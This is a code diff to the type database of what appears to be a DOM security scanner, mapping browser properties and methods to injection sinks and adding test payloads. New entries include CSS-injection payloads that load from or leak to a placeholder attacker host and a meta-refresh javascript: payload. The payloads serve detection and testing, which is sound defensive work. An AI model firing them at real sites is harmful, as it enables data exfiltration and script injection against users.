@@ -251,17 +251,23 @@ const DEFAULT_TYPE_DB = {
         body:        { readType: 'HTMLElement', domIdentity: 'singleton' },
         documentElement: { readType: 'HTMLElement', domIdentity: 'singleton' },
         head:        { readType: 'HTMLElement', domIdentity: 'singleton' },
+        activeElement: { readType: 'HTMLElement' },
+        currentScript: { readType: 'HTMLScriptElement' },
         implementation: { readType: 'DOMImplementation' },
       },
       methods: {
         createElement: {
           returnType: { fromArg: 0, map: {}, default: 'HTMLElement' },
         },
+        createElementNS: {
+          returnType: { fromArg: 1, map: {}, default: 'HTMLElement' },
+        },
         createTextNode:    { returnType: 'Node' },
         createDocumentFragment: { returnType: 'DocumentFragment' },
         createRange:       { returnType: 'Range' },
         getElementById:    { returnType: 'HTMLElement', domIdentity: 'arg:0' },
         getElementsByTagName: { returnType: 'HTMLCollection' },
+        getElementsByTagNameNS: { returnType: 'HTMLCollection' },
         getElementsByClassName: { returnType: 'HTMLCollection' },
         querySelector:     { returnType: 'HTMLElement', domIdentity: 'arg:0' },
         querySelectorAll:  { returnType: 'NodeList' },
@@ -346,7 +352,7 @@ const DEFAULT_TYPE_DB = {
           args: [{ sink: 'code', severity: 'high', exploit: 'js-expression' }],
           restSink: { sink: 'code', severity: 'high', exploit: 'js-expression' },
         },
-        open: { args: [{ sink: 'navigation', severity: 'medium', exploit: 'url-javascript-scheme' }] },
+        open: { args: [{ sink: 'navigation', severity: 'medium', exploit: 'url-javascript-scheme' }], returnType: 'Window' },
         postMessage: {},
         importScripts: {
           args: [{ sink: 'url', severity: 'high', exploit: 'url-script' }],
@@ -374,7 +380,10 @@ const DEFAULT_TYPE_DB = {
         // HTMLStyleElement) override with stronger sinks. Carrying
         // sink:'text' here means unknown-tag writes resolve to the
         // safe baseline rather than scanning every subtype.
-        textContent: { sink: 'text', severity: 'safe' },
+        textContent:   { sink: 'text', severity: 'safe' },
+        ownerDocument: { readType: 'Document' },
+        parentElement: { readType: 'HTMLElement' },
+        parentNode:    { readType: 'Node' },
       },
       methods: {
         appendChild:  { args: [{}] },
@@ -390,6 +399,7 @@ const DEFAULT_TYPE_DB = {
       extends: 'DocumentFragment',
       props: {
         innerHTML: { sink: 'html', exploit: 'html-innerHTML' },
+        host:      { readType: 'HTMLElement' },
       },
       methods: {
         setHTMLUnsafe:    { args: [{ sink: 'html', exploit: 'html-innerHTML' }] },
@@ -400,10 +410,10 @@ const DEFAULT_TYPE_DB = {
     },
     CSSStyleDeclaration: {
       props: {
-        cssText: { sink: 'css', severity: 'medium' },
+        cssText: { sink: 'css', severity: 'medium', exploit: 'css-injection' },
       },
       methods: {
-        setProperty: { args: [{}, { sink: 'css', severity: 'low' }] },
+        setProperty: { args: [{}, { sink: 'css', severity: 'low', exploit: 'css-injection' }] },
       },
     },
     Element: {
@@ -423,6 +433,10 @@ const DEFAULT_TYPE_DB = {
         dataset:    { readType: 'DOMStringMap', domIdentity: 'derived' },
         shadowRoot: { readType: 'ShadowRoot' },
         style:      { readType: 'CSSStyleDeclaration' },
+        firstElementChild:      { readType: 'HTMLElement' },
+        lastElementChild:       { readType: 'HTMLElement' },
+        nextElementSibling:     { readType: 'HTMLElement' },
+        previousElementSibling: { readType: 'HTMLElement' },
       },
       methods: {
         insertAdjacentHTML: { args: [{}, { sink: 'html', exploit: 'html-innerHTML' }] },
@@ -458,6 +472,7 @@ const DEFAULT_TYPE_DB = {
         querySelector:     { returnType: 'HTMLElement', domIdentity: 'arg:0' },
         querySelectorAll:  { returnType: 'NodeList' },
         getElementsByTagName:   { returnType: 'HTMLCollection' },
+        getElementsByTagNameNS: { returnType: 'HTMLCollection' },
         getElementsByClassName: { returnType: 'HTMLCollection' },
         closest:           { returnType: 'HTMLElement' },
         matches:           { args: [{}] },
@@ -473,8 +488,10 @@ const DEFAULT_TYPE_DB = {
     HTMLIFrameElement: {
       extends: 'HTMLElement',
       props: {
-        src:    { sink: 'url',  exploit: 'url-javascript-scheme' },
-        srcdoc: { sink: 'html', exploit: 'html-document-write'   },
+        src:             { sink: 'url',  exploit: 'url-javascript-scheme' },
+        srcdoc:          { sink: 'html', exploit: 'html-document-write'   },
+        contentWindow:   { readType: 'Window' },
+        contentDocument: { readType: 'Document' },
       },
     },
     HTMLScriptElement: {
@@ -492,11 +509,19 @@ const DEFAULT_TYPE_DB = {
     },
     HTMLObjectElement: {
       extends: 'HTMLElement',
-      props: { data: { sink: 'url', exploit: 'url-javascript-scheme' } },
+      props: {
+        data:            { sink: 'url', exploit: 'url-javascript-scheme' },
+        contentWindow:   { readType: 'Window' },
+        contentDocument: { readType: 'Document' },
+      },
     },
     HTMLFrameElement: {
       extends: 'HTMLElement',
-      props: { src: { sink: 'url', exploit: 'url-javascript-scheme' } },
+      props: {
+        src:             { sink: 'url', exploit: 'url-javascript-scheme' },
+        contentWindow:   { readType: 'Window' },
+        contentDocument: { readType: 'Document' },
+      },
     },
     HTMLAnchorElement: {
       extends: 'HTMLElement',
@@ -517,6 +542,10 @@ const DEFAULT_TYPE_DB = {
       extends: 'HTMLElement',
       props: { href: { sink: 'url', exploit: 'url-javascript-scheme' } },
     },
+    HTMLMetaElement: {
+      extends: 'HTMLElement',
+      props: { content: { sink: 'url', severity: 'medium', exploit: 'meta-refresh' } },
+    },
     HTMLFormElement: {
       extends: 'HTMLElement',
       props: { action: { sink: 'url', exploit: 'url-javascript-scheme' } },
@@ -532,8 +561,8 @@ const DEFAULT_TYPE_DB = {
     HTMLStyleElement: {
       extends: 'HTMLElement',
       props: {
-        textContent: { sink: 'css' },
-        innerText:   { sink: 'css' },
+        textContent: { sink: 'css', exploit: 'css-injection' },
+        innerText:   { sink: 'css', exploit: 'css-injection' },
       },
     },
     HTMLImageElement: { extends: 'HTMLElement' },
@@ -1041,6 +1070,7 @@ const DEFAULT_TYPE_DB = {
     area:   'HTMLAreaElement',
     base:   'HTMLBaseElement',
     link:   'HTMLLinkElement',
+    meta:   'HTMLMetaElement',
     form:   'HTMLFormElement',
     input:  'HTMLInputElement',
     button: 'HTMLButtonElement',
@@ -1160,17 +1190,34 @@ const DEFAULT_TYPE_DB = {
         { name: 'embedded-semi', trigger: 'contains', payload: ';alert(1);' },
       ],
     },
+    // CSS injection (`style.textContent`, `el.style.cssText`,
+    // `el.style.setProperty`): exfiltration / UI redressing via
+    // injected url() rule.
+    'css-injection': {
+      attempts: [
+        { name: 'css-url-exfil', trigger: 'contains', payload: 'body{background:url(https://attacker.invalid/leak)}' },
+        { name: 'css-import',    trigger: 'contains', payload: '@import url(https://attacker.invalid/x.css);' },
+      ],
+    },
+    // `<meta http-equiv="refresh" content="...">` redirect / script URI.
+    'meta-refresh': {
+      attempts: [
+        { name: 'meta-refresh-url', trigger: 'contains', payload: '0;url=javascript:alert(1)' },
+      ],
+    },
   },
 };
 
-// Wire createElement's dynamic return-type map from tagMap so
-// the two stay in sync. Kept here (not inline in the Document
-// descriptor above) so tagMap remains the single source of
+// Wire createElement / createElementNS dynamic return-type maps
+// from tagMap so they stay in sync. Kept here (not inline in the
+// Document descriptor above) so tagMap remains the single source of
 // truth.
 (function () {
   var map = DEFAULT_TYPE_DB.types.Document.methods.createElement.returnType.map;
+  var nsMap = DEFAULT_TYPE_DB.types.Document.methods.createElementNS.returnType.map;
   for (var tag in DEFAULT_TYPE_DB.tagMap) {
     map[tag] = DEFAULT_TYPE_DB.tagMap[tag];
+    nsMap[tag] = DEFAULT_TYPE_DB.tagMap[tag];
   }
   // Wire Element.setAttribute's sinkIfArgEquals.values to
   // db.attrSinks so attribute classification has exactly one
